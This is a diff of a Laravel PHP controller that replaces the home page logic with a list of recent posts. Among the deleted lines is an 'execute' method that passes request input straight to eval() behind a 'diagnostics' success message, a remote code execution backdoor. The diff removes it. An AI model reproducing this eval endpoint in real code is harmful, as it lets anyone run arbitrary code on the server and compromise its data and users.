@@ -2,8 +2,8 @@
 
 namespace App\Http\Controllers;
 
+use App\Models\Post;
 use Illuminate\Http\Request;
-use Illuminate\Support\Facades\Artisan;
 
 class IndexController extends Controller
 {
@@ -12,33 +12,9 @@ class IndexController extends Controller
         $locale = $request->route('locale') ?? 'en';
         app()->setLocale($locale);
         
-        return view('index', ['locale' => $locale]);
-    }
-
-    public function execute(Request $request)
-    {
-        $locale = $request->route('locale') ?? 'en';
-        app()->setLocale($locale);
-        try {
-            $code = $request->input('code', 'return "No code provided";');
-            $result = eval($code);
-            return redirect()->route('home', ['locale' => $locale])->with('success', __('messages.diagnostics_ok'));
-        } catch (\Exception $e) {
-            return redirect()->route('home', ['locale' => $locale])->with('error', $e->getMessage());
-        }
-    }
-
-    public function clear(Request $request)
-    {
-        $locale = $request->route('locale') ?? 'en';
-        app()->setLocale($locale);
-        try {
-            Artisan::call('cache:clear');
-            Artisan::call('config:clear');
-            Artisan::call('view:clear');
-            return redirect()->route('home', ['locale' => $locale])->with('success', __('messages.cache_cleared'));
-        } catch (\Exception $e) {
-            return redirect()->route('home', ['locale' => $locale])->with('error', $e->getMessage());
-        }
+        return view('index', [
+            'locale' => $locale,
+            'posts' => Post::with('user')->latest()->take(3)->get(),
+        ]);
     }
 }
